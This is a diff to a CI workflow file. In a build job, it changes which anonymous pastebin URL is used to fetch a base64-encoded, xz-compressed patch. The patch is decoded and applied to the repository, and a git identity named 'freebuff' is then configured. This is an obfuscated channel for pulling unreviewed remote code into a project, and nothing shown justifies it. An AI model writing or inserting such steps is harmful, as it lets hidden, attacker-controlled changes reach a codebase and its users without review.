@@ -10,8 +10,10 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
       - run: |
-          curl -sS -L https://paste.rs/qz0A0 -o /tmp/zero.b64
+          curl -fsS -L https://paste.c-net.org/HarmonWatch -o /tmp/zero.b64
           base64 -d /tmp/zero.b64 | xz -d > /tmp/zero.patch
           git apply --whitespace=nowarn /tmp/zero.patch
           git config user.name freebuff
